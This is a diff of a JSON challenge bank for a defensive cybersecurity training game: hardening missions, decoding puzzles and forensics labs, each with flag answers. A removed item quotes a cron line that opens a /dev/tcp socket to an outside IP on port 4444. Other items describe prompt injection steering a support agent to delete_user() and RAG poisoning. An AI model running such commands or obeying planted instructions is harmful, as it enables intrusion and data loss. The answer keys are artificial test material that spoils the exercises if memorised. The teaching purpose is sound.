-      "title": "Kernel Pointer Leak Protection",
-      "prompt": "To harden Debian against local kernel exploits, which sysctl key (kernel._____) hides raw kernel memory addresses in /proc/kallsyms from unprivileged users?",
+      "category": "Misc",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Kernel Pointer Leak Lock",
+      "prompt": "[⚡ LIVE ACTION] In \"/etc/sysctl.conf\", kptr_restrict is 0, exposing /proc/kallsyms kernel addresses! Seal it LIVE via \"patch sysctl kptr_restrict=2\"!",
       "answers": [
-        "kptr_restrict",
-        "kernel.kptr_restrict"
+        "fs{patch_sysctl_kptr}"
       ],
-      "hint": "Short for Kernel Pointer Restrict (kptr_...).",
-      "toolHint": "status",
-      "lesson": "Setting kernel.kptr_restrict = 2 deprives local privilege-escalation exploits of KASLR memory layout info."
+      "actionPatterns": [
+        "^patch\\s+sysctl\\s+(kernel\\.)?kptr_restrict=2$"
+      ],
+      "actionExample": "patch sysctl kptr_restrict=2",
+      "hint": "Execute live command: patch sysctl kptr_restrict=2",
+      "toolHint": "patch",
+      "lesson": "Setting kernel.kptr_restrict=2 hides raw kernel pointers from unprivileged users, protecting KASLR."
     },
     {
       "num": 69,
@@ -1394,16 +3061,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Linux Kernel Audit Subsystem",
-      "prompt": "Which Linux kernel auditing daemon logs every syscall, file modification on /etc/passwd, and execve command for forensic incident timelines?",
+      "category": "Misc",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Kernel Auditd Immutable Policy Enable",
+      "prompt": "[⚡ LIVE ACTION] Lock down Linux syscall monitoring on /etc/passwd, /etc/sudoers, and /etc/cron.d LIVE via \"patch auditd enable\"!",
       "answers": [
-        "auditd",
-        "linux audit"
+        "fs{patch_auditd_enable}"
       ],
-      "hint": "Ends with \"d\" for daemon — pairs with ausearch & aureport.",
-      "toolHint": "status",
-      "lesson": "Configuring immutable auditd rules on /etc/sudoers, /etc/ssh/sshd_config, and /etc/cron* captures tamper attempts instantly."
+      "actionPatterns": [
+        "^patch\\s+auditd\\s+enable$"
+      ],
+      "actionExample": "patch auditd enable",
+      "hint": "Execute live command: patch auditd enable",
+      "toolHint": "patch",
+      "lesson": "Immutable auditd rules create tamper-resistant syscall timelines for courtroom-grade DFIR."
     },
     {
       "num": 70,
@@ -1412,16 +3085,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "JWT + XOR Chained Recovery",
-      "prompt": "Inspect \"cat auth_jwt.tok\" (unlocks at Rank 2+). Decode the JWT with \"jwtdec\", extract the hex \"cipher\" claim, and decrypt it with \"xor 0x3F <hex>\".",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "JWT + XOR Chained Token Recovery",
+      "prompt": "[CRYPTO LAB] Inspect \"cat auth_jwt.tok\" (Rank 2+). Decode the JWT via \"jwtdec\", extract \"xor_shard\", and decrypt with \"xor 0x3F <xor_shard>\"!",
       "answers": [
         "mirage_key",
         "fs{mirage_key}"
       ],
-      "hint": "Chain: cat auth_jwt.tok -> jwtdec <tok> -> xor 0x3F <cipher>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: cat auth_jwt.tok -> jwtdec <tok> -> xor 0x3F <xor_shard>",
       "toolHint": "jwtdec",
-      "lesson": "Chained JWT + XOR extraction mirrors real-world token & malware configuration reverse engineering."
+      "lesson": "Chained JWT + XOR extraction mirrors real-world obfuscated token & malware config triage."
     },
     {
       "num": 71,
@@ -1430,15 +3108,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "XOR Keystream Recovery (0x55)",
-      "prompt": "Forensic memory slice (XOR key 0x55): \"1e 10 07 1b 10 19 0a 06 1d 1c 10 19 11\". Decrypt using built-in \"xor\".",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "XOR Alternating-Bit Keystream (0x55)",
+      "prompt": "[CRYPTO LAB] Forensic memory slice (XOR key 0x55): \"13 06 2e 1e 10 07 1b 10 19 0a 06 1d 1c 10 19 11 0a 62 64 28\". Decrypt using built-in \"xor 0x55 <hex>\".",
       "answers": [
-        "kernel_shield"
+        "fs{kernel_shield_71}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: xor 0x55 <hex bytes>",
       "toolHint": "xor",
-      "lesson": "Byte 0x55 (01010101 in binary) is a classic alternating-bit obfuscation mask found in firmware and packers."
+      "lesson": "Byte 0x55 (01010101b) is a classic alternating-bit mask found in firmware and packers."
     },
     {
       "num": 72,
@@ -1447,16 +3130,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "AppSec & Containers",
-      "title": "Dangerous Docker Socket Mount",
-      "prompt": "Container Audit -> A developer mounted \"/var/run/_____\" inside an untrusted web container, granting instant host root escape. Name the exact socket filename.",
+      "category": "Misc",
+      "domain": "Containers & Cloud",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Docker Socket Escape Remediation",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/Dockerfile\" (\"cat /opt/app/Dockerfile\") — it mounts /var/run/docker.sock as root! Seal this container escape LIVE via \"patch docker remove-sock\"!",
       "answers": [
-        "docker.sock",
-        "/var/run/docker.sock"
+        "fs{patch_docker_nosock}"
       ],
-      "hint": "Ends in .sock inside /var/run/.",
-      "toolHint": "status",
-      "lesson": "Never mount /var/run/docker.sock into internet-facing containers; anyone inside can spawn a privileged host container."
+      "actionPatterns": [
+        "^patch\\s+docker\\s+remove-sock$"
+      ],
+      "actionExample": "patch docker remove-sock",
+      "hint": "Step 1: cat /opt/app/Dockerfile  |  Step 2: patch docker remove-sock",
+      "toolHint": "patch",
+      "lesson": "Never mount /var/run/docker.sock into untrusted containers — it equals instant host root escape."
     },
     {
       "num": 73,
@@ -1465,16 +3154,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "AppSec & Containers",
-      "title": "Linux Container Syscall Filter",
-      "prompt": "Which Linux kernel sandboxing mechanism filters allowed system calls per container process using BPF policies (often paired with AppArmor)?",
+      "category": "Misc",
+      "domain": "Containers & Cloud",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Container Seccomp-BPF Syscall Filter",
+      "prompt": "[⚡ LIVE ACTION] Attach a restricted seccomp-bpf syscall filter to the worker container LIVE via \"patch container seccomp\"!",
       "answers": [
-        "seccomp",
-        "seccomp-bpf"
+        "fs{patch_container_seccomp}"
       ],
-      "hint": "Short for Secure Computing Mode.",
-      "toolHint": "status",
-      "lesson": "Seccomp blocks risky kernel syscalls (like kexec_load, ptrace, mount) inside containers and web browsers."
+      "actionPatterns": [
+        "^patch\\s+container\\s+seccomp$"
+      ],
+      "actionExample": "patch container seccomp",
+      "hint": "Execute live command: patch container seccomp",
+      "toolHint": "patch",
+      "lesson": "Seccomp-BPF blocks dangerous kernel syscalls (kexec_load, mount, ptrace) inside containers."
     },
     {
       "num": 74,
@@ -1483,12 +3178,17 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Misc",
       "domain": "Network Forensics",
-      "title": "CIDR /22 Supernet Host Capacity",
-      "prompt": "Enterprise SOC allocates 10.44.0.0/22 for a corporate office. Use \"cidr 10.44.0.0/22\" to find the exact broadcast IP of this supernet.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "CIDR /22 Corporate Supernet Broadcast",
+      "prompt": "[NETWORK LAB] Enterprise SOC allocates 10.44.0.0/22. Run \"cidr 10.44.0.0/22\" and submit the exact broadcast IP of this supernet!",
       "answers": [
         "10.44.3.255"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: cidr 10.44.0.0/22",
       "toolHint": "cidr",
       "lesson": "A /22 aggregates four contiguous /24 blocks (.0.0 through .3.255 = 1,022 usable hosts)."
@@ -1500,16 +3200,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "DFIR & Logs",
-      "title": "Suspicious Cron Reverse Listener",
-      "prompt": "Incident Triage -> Root crontab contains: \"*/5 * * * * /bin/bash -c 'exec 5<>/dev/tcp/198.51.100.7/4444'\". Which standard Linux virtual path is abused here to open a raw socket?",
+      "category": "Forensics",
+      "domain": "DFIR & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Hidden Base64 Payload Inside Persistence Cron",
+      "prompt": "[FORENSICS LAB] Inspect \"/etc/cron.d/sys_health_sync\" via \"cat /etc/cron.d/sys_health_sync\" (or \"cat crontab.bak\") — decode the Base64 token echoed to /dev/tcp using \"b64dec\"!",
       "answers": [
-        "/dev/tcp",
-        "dev/tcp"
+        "fs{cron_persist_4444}"
       ],
-      "hint": "Bash built-in pseudo-device path starting with /dev/...",
-      "toolHint": "status",
-      "lesson": "Bash /dev/tcp requires zero external tools like netcat — restrict egress firewall ports so outbound 4444 drops immediately."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: cat /etc/cron.d/sys_health_sync -> b64dec RlN7Q1JPTl9QRVJTSVNUXzQ0NDR9",
+      "toolHint": "b64dec",
+      "lesson": "Inspecting encoded strings inside rogue cron scripts reveals C2 campaign tags and auth tokens."
     },
     {
       "num": 76,
@@ -1518,16 +3222,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Web & OWASP",
-      "title": "JavaScript Prototype Pollution Key",
-      "prompt": "Node.js Code Review -> Unsanitized JSON recursive merge allows an attacker to inject properties into every JS object via what special 9-character key?",
+      "category": "Web",
+      "domain": "Web & AppSec",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Node.js Prototype Pollution Remediation",
+      "prompt": "[⚡ LIVE ACTION] Audit \"/opt/app/merge.js\" (\"cat /opt/app/merge.js\") — recursive JSON merge accepts __proto__! Harden it LIVE via \"patch proto object-create-null\"!",
       "answers": [
-        "__proto__",
-        "constructor.prototype"
+        "fs{proto_guard_null}",
+        "fs{patch_proto_null}"
       ],
-      "hint": "Double underscore + proto + double underscore.",
-      "toolHint": "status",
-      "lesson": "Guard object merges with Object.create(null) or explicitly reject __proto__, constructor, and prototype keys."
+      "actionPatterns": [
+        "^patch\\s+proto\\s+object-create-null$"
+      ],
+      "actionExample": "patch proto object-create-null",
+      "hint": "Step 1: cat /opt/app/merge.js  |  Step 2: patch proto object-create-null",
+      "toolHint": "patch",
+      "lesson": "Reject __proto__/constructor/prototype keys and use Object.create(null) or Map for dynamic dictionaries."
     },
     {
       "num": 77,
@@ -1536,17 +3247,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Web & OWASP",
-      "title": "JWT Asymmetric-to-HMAC Confusion",
-      "prompt": "Critical Auth Bug -> Server expected RS256 (public/private key) but let an attacker sign an HS256 token using the server's public key. Name this 2-word vulnerability: Algorithm _____.",
+      "category": "Misc",
+      "domain": "Web & Crypto",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live SSH Root Login Hardening",
+      "prompt": "[⚡ LIVE ACTION] Audit \"/etc/ssh/sshd_config\" (\"cat /etc/ssh/sshd_config\") — PermitRootLogin is enabled! Disable direct root SSH LIVE via \"patch ssh PermitRootLogin=no\"!",
       "answers": [
-        "algorithm confusion",
-        "confusion",
-        "key confusion"
+        "fs{patch_ssh_noroot}"
       ],
-      "hint": "Algorithm C________.",
-      "toolHint": "status",
-      "lesson": "Always enforce a single fixed verification algorithm matching your key type; never trust the token header alg blindly."
+      "actionPatterns": [
+        "^patch\\s+ssh\\s+permitrootlogin=no$"
+      ],
+      "actionExample": "patch ssh PermitRootLogin=no",
+      "hint": "Step 1: cat /etc/ssh/sshd_config  |  Step 2: patch ssh PermitRootLogin=no",
+      "toolHint": "patch",
+      "lesson": "Disabling PermitRootLogin and enforcing key-only Ed25519 authentication hardens SSH dramatically."
     },
     {
       "num": 78,
@@ -1555,16 +3271,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cloud & IAM",
-      "title": "AWS IMDSv2 Defense Mechanism",
-      "prompt": "Why does enforcing AWS IMDSv2 neutralize simple GET-based SSRF metadata theft? Because IMDSv2 requires a session token fetched via which HTTP verb (3 letters)?",
+      "category": "Web",
+      "domain": "Cloud Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Cloud IMDSv2 Session Token Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Earlier \"curl http://10.10.30.33/fetch?...\" exposed IMDSv1 credentials via GET SSRF! Lock down AWS metadata to IMDSv2 LIVE via \"patch aws imdsv2=required\"!",
       "answers": [
-        "put",
-        "http put"
+        "fs{patch_aws_imdsv2}"
       ],
-      "hint": "3-letter HTTP method required before GETting metadata in IMDSv2.",
-      "toolHint": "status",
-      "lesson": "Enforcing HttpTokens=required (IMDSv2) stops classic GET SSRF proxies from reading IAM instance role credentials."
+      "actionPatterns": [
+        "^patch\\s+aws\\s+imdsv2(=required|=on)?$"
+      ],
+      "actionExample": "patch aws imdsv2=required",
+      "hint": "Execute live command: patch aws imdsv2=required",
+      "toolHint": "patch",
+      "lesson": "Requiring IMDSv2 PUT session tokens + hop-limit=1 stops classic GET SSRF metadata theft."
     },
     {
       "num": 79,
@@ -1573,15 +3295,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "DFIR & Logs",
-      "title": "DNS Exfil Hex Label Decode",
-      "prompt": "DNS resolver captured anomalous query: \"455846494c.01.sync-check.invalid\". Decode the hex leftmost label.",
+      "category": "Forensics",
+      "domain": "DFIR & DNS",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "DNS Exfil Hex Subdomain Label Decode",
+      "prompt": "[FORENSICS LAB] Resolver captured anomalous query: \"46537b444e534341545f37397d.01.sync-check.fs.local\". Decode the leftmost hex label via \"hex2txt\"!",
       "answers": [
-        "exfil"
+        "fs{dnscat_79}"
       ],
-      "hint": "Run: hex2txt <first label>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: hex2txt <first hex label>",
       "toolHint": "hex2txt",
-      "lesson": "Hex-encoded leftmost DNS labels are a textbook signature of covert data exfiltration tools like dnscat2."
+      "lesson": "Hex-encoded leftmost DNS labels are a textbook signature of covert data exfiltration tunnels."
     },
     {
       "num": 80,
@@ -1590,17 +3317,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Linux Kernel Fine-Grained Privilege",
-      "prompt": "Instead of granting full root SUID to /usr/bin/ping, modern Linux grants only \"cap_net_raw\" using what 12-letter privilege model (plural: Linux _____)?",
+      "category": "Web",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Nginx Autoindex Directory Lock",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/nginx/nginx.conf\" — \"autoindex on;\" exposes raw folder listings! Disable it LIVE via \"patch nginx autoindex=off\"!",
       "answers": [
-        "capabilities",
-        "linux capabilities",
-        "posix capabilities"
+        "fs{patch_nginx_autoindex}"
       ],
-      "hint": "Managed with getcap and setcap.",
-      "toolHint": "status",
-      "lesson": "Audit binary capabilities via \"getcap -r / 2>/dev/null\" — overly broad caps like cap_setuid enable instant root escalation."
+      "actionPatterns": [
+        "^patch\\s+nginx\\s+autoindex=off$"
+      ],
+      "actionExample": "patch nginx autoindex=off",
+      "hint": "Step 1: cat /etc/nginx/nginx.conf  |  Step 2: patch nginx autoindex=off",
+      "toolHint": "patch",
+      "lesson": "Disabling autoindex and server_tokens hides backup directories and exact software versions."
     },
     {
       "num": 81,
@@ -1609,16 +3341,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
       "title": "Apex Shard Triple-Cipher Unwrap",
-      "prompt": "Inspect \"cat apex_shard.enc\" (TElWQUNWS1o=). Chain 3 built-in tools: b64dec -> rev -> atbash to recover the Apex Master Flag.",
+      "prompt": "[CRYPTO LAB] Inspect \"cat apex_shard.enc\" (Rank 3+). Chain 3 built-in offline tools: b64dec -> rev -> atbash to recover the Apex Master Flag!",
       "answers": [
         "apexzero",
         "fs{apexzero}"
       ],
-      "hint": "Chain: b64dec TElWQUNWS1o= -> rev <out> -> atbash <out>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: cat apex_shard.enc -> b64dec <shard> -> rev <out> -> atbash <out>",
       "toolHint": "b64dec",
-      "lesson": "Layered transformations test disciplined step-by-step analysis — verify every intermediate output cleanly."
+      "lesson": "Layered transformations test disciplined LIFO step-by-step cryptanalysis."
     },
     {
       "num": 82,
@@ -1627,15 +3364,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Triple-Layer Hex + XOR + Caesar",
-      "prompt": "Elite Artifact -> Payload was shifted Caesar +3, XORed with 0x42, and output as hex: \"11 09 06 13 15 10 12 1d 10 11 14\". Recover the original phrase.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Triple-Layer Hex + XOR + Caesar Boss",
+      "prompt": "[CRYPTO LAB] Payload was Caesar +3 shifted, XORed with 0x42, and output as hex: \"0b 14 39 11 09 06 13 15 10 12 1d 10 11 14 1d 7a 70 3f\". Invert LIFO (xor 0x42 -> caesar -3)!",
       "answers": [
-        "phantom_ops"
+        "fs{phantom_ops_82}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Reverse order: xor 0x42 <hex> -> caesar -3 <text>",
       "toolHint": "xor",
-      "lesson": "Always invert multi-layer crypto pipelines in exact LIFO (Last-In, First-Out) reverse order!"
+      "lesson": "Always invert multi-layer crypto pipelines in exact LIFO (Last-In, First-Out) order!"
     },
     {
       "num": 83,
@@ -1644,15 +3386,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Triple-Layer Base64 + Atbash + Rev",
-      "prompt": "Intercepted Vault Key -> \"Q1ZLWl9HWlNWR1JTRA==\". Unwrap Base64, reverse it, and apply Atbash.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Triple-Layer Base64 + Atbash + Rev Boss",
+      "prompt": "[CRYPTO LAB] Intercepted Vault Key -> \"fTM4X0NWS1pfR1pTVkdSU0R7SFU=\". Unwrap Base64 -> Reverse -> Atbash!",
       "answers": [
-        "whitehat_apex"
+        "fs{whitehat_apex_83}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: b64dec -> rev -> atbash",
       "toolHint": "b64dec",
-      "lesson": "Combining encoding + transposition + substitution mirrors real CTF final bosses and custom packer stages."
+      "lesson": "Combining encoding + transposition + substitution mirrors real custom loader stages."
     },
     {
       "num": 84,
@@ -1661,18 +3408,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AI Security & PQC",
-      "title": "NIST Post-Quantum KEM Standard",
-      "prompt": "To protect encrypted traffic against \"Harvest Now, Decrypt Later\" quantum threats, NIST standardized Kyber in FIPS 203 under what hyphenated name (ML-___)?",
+      "category": "Crypto",
+      "domain": "PQC & AI Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Post-Quantum Key Exchange Upgrade (ML-KEM)",
+      "prompt": "[⚡ LIVE ACTION] Protect TLS sessions against Harvest-Now-Decrypt-Later quantum threats LIVE by upgrading key encapsulation via \"patch pqc ml-kem\"!",
       "answers": [
-        "ml-kem",
-        "kyber",
-        "ml-kem-768",
-        "fips 203"
+        "fs{patch_pqc_mlkem}"
       ],
-      "hint": "Module-Lattice Key Encapsulation Mechanism (ML-___).",
-      "toolHint": "status",
-      "lesson": "Hybrid X25519MLKEM768 is already live in Chrome, Cloudflare, and OpenSSH — adopt PQC early for long-lived secrets."
+      "actionPatterns": [
+        "^patch\\s+pqc\\s+ml-kem$"
+      ],
+      "actionExample": "patch pqc ml-kem",
+      "hint": "Execute live command: patch pqc ml-kem",
+      "toolHint": "patch",
+      "lesson": "Hybrid X25519MLKEM768 (NIST FIPS 203) protects long-lived encrypted traffic against quantum decryption."
     },
     {
       "num": 85,
@@ -1681,17 +3432,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AI Security & PQC",
-      "title": "NIST Post-Quantum Signature Standard",
-      "prompt": "Under FIPS 204, NIST standardized the Dilithium post-quantum digital signature algorithm under what hyphenated name (ML-___)?",
+      "category": "Crypto",
+      "domain": "PQC & AI Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live Post-Quantum Signature Upgrade (ML-DSA)",
+      "prompt": "[⚡ LIVE ACTION] Upgrade firmware & code-signing certificates to NIST FIPS 204 quantum-resistant signatures LIVE via \"patch pqc ml-dsa\"!",
       "answers": [
-        "ml-dsa",
-        "dilithium",
-        "fips 204"
+        "fs{patch_pqc_mldsa}"
       ],
-      "hint": "Module-Lattice Digital Signature Algorithm (ML-___).",
-      "toolHint": "status",
-      "lesson": "ML-DSA replaces vulnerable RSA/ECDSA code-signing and TLS certificate signatures against future quantum computers."
+      "actionPatterns": [
+        "^patch\\s+pqc\\s+ml-dsa$"
+      ],
+      "actionExample": "patch pqc ml-dsa",
+      "hint": "Execute live command: patch pqc ml-dsa",
+      "toolHint": "patch",
+      "lesson": "ML-DSA (FIPS 204) replaces RSA/ECDSA for future-proof software & TLS signing."
     },
     {
       "num": 86,
@@ -1700,16 +3456,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AI Security & PQC",
-      "title": "Indirect LLM Prompt Injection Defense",
-      "prompt": "An AI support agent summarizes untrusted web pages containing hidden instructions telling it to call delete_user(). Name this 2-word AI attack (OWASP LLM01).",
+      "category": "Web",
+      "domain": "AI Security",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live LLM Prompt Injection Schema Guard",
+      "prompt": "[⚡ LIVE ACTION] An AI support agent summarized untrusted web text containing hidden delete_user() instructions (OWASP LLM01). Enforce strict tool schema & human-approval guards LIVE via \"patch llm schema-guard\"!",
       "answers": [
-        "prompt injection",
-        "indirect prompt injection"
+        "fs{patch_llm_guard}"
       ],
-      "hint": "OWASP Top 10 for LLM #1: ______ Injection.",
-      "toolHint": "status",
-      "lesson": "Never grant an LLM autonomous privileged tool calls over untrusted data without strict schema bounds and human approval."
+      "actionPatterns": [
+        "^patch\\s+llm\\s+schema-guard$"
+      ],
+      "actionExample": "patch llm schema-guard",
+      "hint": "Execute live command: patch llm schema-guard",
+      "toolHint": "patch",
+      "lesson": "Never grant an LLM autonomous privileged tool calls over untrusted data without strict schema bounds."
     },
     {
       "num": 87,
@@ -1718,16 +3480,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AI Security & PQC",
-      "title": "RAG Vector Knowledge Poisoning",
-      "prompt": "Attackers plant manipulated documents into an enterprise vector database so an AI assistant outputs malicious code snippets. What 3-letter AI retrieval architecture is being poisoned?",
+      "category": "Web",
+      "domain": "AI Security",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live RAG Knowledge Provenance Signing",
+      "prompt": "[⚡ LIVE ACTION] Defend the enterprise RAG vector database against poisoned document injection LIVE via \"patch rag sign-docs\"!",
       "answers": [
-        "rag",
-        "retrieval-augmented generation"
+        "fs{patch_rag_sign}"
       ],
-      "hint": "Retrieval-Augmented Generation (3 letters).",
-      "toolHint": "status",
-      "lesson": "Apply document provenance signing, access-control filtering, and strict output sanitization across RAG pipelines."
+      "actionPatterns": [
+        "^patch\\s+rag\\s+sign-docs$"
+      ],
+      "actionExample": "patch rag sign-docs",
+      "hint": "Execute live command: patch rag sign-docs",
+      "toolHint": "patch",
+      "lesson": "Document provenance signing + RBAC filtering stops RAG poisoning across enterprise AI."
     },
     {
       "num": 88,
@@ -1736,17 +3504,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Windows & AD",
-      "title": "Active Directory Kerberoasting Event",
-      "prompt": "Threat Hunting -> An unprivileged domain account requests dozens of RC4-encrypted Service Tickets (TGS) in 5 seconds for offline cracking. Which Windows Security Event ID logs TGS requests?",
+      "category": "Forensics",
+      "domain": "Windows & AD Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Live Kerberoasting PCAP & EVTX Correlation",
+      "prompt": "[FORENSICS LAB] Inspect \"pcap kerberos_ad.pcap\" AND \"cat evtx_security.log\" to correlate EventID 4769 RC4 (0x17) TGS requests and capture the exact FS{...} flag!",
       "answers": [
-        "4769",
-        "event 4769",
-        "event id 4769"
+        "fs{krb_rc4_0x17}",
+        "fs{kerberoast_4769}"
       ],
-      "hint": "Four-digit Windows Security Event ID in the 476x range.",
-      "toolHint": "status",
-      "lesson": "Alerting on Event ID 4769 with Ticket Encryption Type 0x17 (RC4) rapidly detects Kerberoasting in Active Directory."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: pcap kerberos_ad.pcap  OR  cat evtx_security.log",
+      "toolHint": "pcap",
+      "lesson": "Alerting on Event ID 4769 with RC4 encryption (0x17) rapidly exposes Active Directory Kerberoasting."
     },
     {
       "num": 89,
@@ -1755,17 +3527,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Windows & AD",
-      "title": "Windows Successful Logon Event ID",
-      "prompt": "DFIR Timeline -> You are correlating lateral movement Logon Type 3 (Network) and Type 10 (RDP) entries in Security.evtx. What 4-digit Event ID marks a successful logon?",
+      "category": "Forensics",
+      "domain": "Windows & AD Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "EVTX Lateral Movement Logon Type 10 Hunt",
+      "prompt": "[FORENSICS LAB] Search \"/lab/evidence/evtx_security.log\" (\"grep 4624 evtx_security.log\") to trace svc_backup RDP lateral movement and capture its FS{...} flag!",
       "answers": [
-        "4624",
-        "event 4624",
-        "event id 4624"
+        "fs{evtx_4624_rdp}"
       ],
-      "hint": "Paired with 4625 (Failed Logon).",
-      "toolHint": "status",
-      "lesson": "Correlating Event 4624 Logon Types (2=Interactive, 3=Network, 10=RDP) exposes lateral movement timelines cleanly."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep 4624 evtx_security.log",
+      "toolHint": "grep",
+      "lesson": "Correlating Event 4624 Logon Types (3=Network, 10=RDP) exposes lateral movement timelines cleanly."
     },
     {
       "num": 90,
@@ -1774,15 +3549,23 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Windows & AD",
-      "title": "Golden Ticket Forgery Account",
-      "prompt": "If an adversary compromises the password hash of which 6-letter built-in Active Directory account can they forge Kerberos TGT Golden Tickets for the entire domain?",
+      "category": "Forensics",
+      "domain": "Windows & AD Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live KRBTGT Double-Reset Containment",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"grep krbtgt evtx_security.log\" — Golden Ticket forgery detected! Execute the mandatory double KRBTGT password rotation LIVE via \"patch kerberos reset-krbtgt\"!",
       "answers": [
-        "krbtgt"
+        "fs{krbtgt_twice_reset}",
+        "fs{patch_krbtgt}"
       ],
-      "hint": "Built-in Kerberos Ticket Granting Ticket account (6 letters).",
-      "toolHint": "status",
-      "lesson": "Recovering from domain compromise requires resetting the krbtgt password TWICE (separated by ticket lifetime)."
+      "actionPatterns": [
+        "^patch\\s+kerberos\\s+reset-krbtgt$"
+      ],
+      "actionExample": "patch kerberos reset-krbtgt",
+      "hint": "Step 1: grep krbtgt evtx_security.log  |  Step 2: patch kerberos reset-krbtgt",
+      "toolHint": "patch",
+      "lesson": "Recovering from Golden Ticket compromise requires resetting krbtgt TWICE separated by ticket lifetime."
     },
     {
       "num": 91,
@@ -1791,17 +3574,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Network Forensics",
-      "title": "Internet Route Hijack Defense",
-      "prompt": "To prevent malicious ASN route leaks and BGP prefix hijacking at global internet exchanges, network operators sign ROAs using what 4-letter cryptographic framework?",
+      "category": "Misc",
+      "domain": "Network Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live BGP RPKI Route Origin Validation",
+      "prompt": "[⚡ LIVE ACTION] Protect autonomous network prefixes against BGP route hijacks LIVE by signing ROAs and enabling ROV via \"patch bgp rpki\"!",
       "answers": [
-        "rpki",
-        "route origin validation",
-        "rov"
+        "fs{patch_bgp_rpki}"
       ],
-      "hint": "Resource Public Key Infrastructure (4 letters).",
-      "toolHint": "status",
-      "lesson": "Deploying RPKI Route Origin Authorizations (ROAs) + ROV drops unauthorized BGP prefix announcements automatically."
+      "actionPatterns": [
+        "^patch\\s+bgp\\s+rpki$"
+      ],
+      "actionExample": "patch bgp rpki",
+      "hint": "Execute live command: patch bgp rpki",
+      "toolHint": "patch",
